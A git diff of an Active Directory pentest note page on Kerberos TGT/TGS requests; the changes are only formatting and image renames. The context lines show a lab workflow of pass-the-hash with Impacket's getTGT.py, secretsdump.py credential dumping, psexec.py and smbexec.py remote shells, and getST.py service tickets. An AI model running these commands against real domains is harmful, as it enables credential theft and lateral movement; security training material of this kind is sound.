@@ -1,6 +1,8 @@
 ---
 description: >-
-  Active Directory security notes for Request TGT / TGS, covering enumeration, Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and validation steps.
+  Active Directory security notes for Request TGT / TGS, covering enumeration,
+  Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and
+  validation steps.
 icon: right-left
 layout:
   width: default
@@ -32,7 +34,7 @@ layout:
 
 Here, we retrieve the TGT of the account as well as its session key.
 
-<figure><img src="../../.gitbook/assets/image (2).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (2) (1).png" alt=""><figcaption></figcaption></figure>
 
 We can then manually query a service ticket.
 
@@ -44,7 +46,7 @@ We can then manually query a service ticket.
 
 This command sends a TGS query to obtain a ticket usable on the targeted service.
 
-<figure><img src="../../.gitbook/assets/image (3).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (3) (1).png" alt=""><figcaption></figcaption></figure>
 
 The ticket can then be injected locally.
 
@@ -54,7 +56,7 @@ The ticket can then be injected locally.
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (4).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (4) (1).png" alt=""><figcaption></figcaption></figure>
 
 We now have a valid ticket for the `cifs` service.
 
@@ -64,7 +66,7 @@ klist
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (5).png" alt="" width="563"><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (5) (1).png" alt="" width="563"><figcaption></figcaption></figure>
 
 From Linux we can do the same thing with Impacket's Kerberos tools.
 
@@ -74,7 +76,7 @@ getTGT.py whoami.local/administrador -hashes :a87f3a337d73085c45f9416be5787d86
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (8).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (8) (1).png" alt=""><figcaption></figcaption></figure>
 
 The Kerberos cache is then loaded into the `KRB5CCNAME` environment variable.
 
@@ -94,7 +96,7 @@ secretsdump.py whoami.local/administrador@ws01.whoami.local -k -no-pass
 
 Here, the secrets of the machine are well extracted.
 
-<figure><img src="../../.gitbook/assets/image (9).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (9) (1).png" alt=""><figcaption></figcaption></figure>
 
 We can also log in with `psexec.py`.
 
@@ -106,7 +108,7 @@ psexec.py whoami.local/administrador@DC01.whoami.local -k -no-pass
 
 This command gives us a remote shell.
 
-<figure><img src="../../.gitbook/assets/image (10).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (10) (1).png" alt=""><figcaption></figcaption></figure>
 
 Autre variante possible : `smbexec.py`.
 
@@ -116,7 +118,7 @@ smbexec.py whoami.local/administrador@DC01.whoami.local -k -no-pass
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (11).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (11) (1).png" alt=""><figcaption></figcaption></figure>
 
 To directly query a service ticket, we can also use `getST.py`.
 
@@ -128,4 +130,4 @@ getST.py -spn cifs/DC01.whoami.local -no-pass -k whoami.local/administrador
 
 We then obtain a reusable service ticket.
 
-<figure><img src="../../.gitbook/assets/image (12).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (12) (1).png" alt=""><figcaption></figcaption></figure>
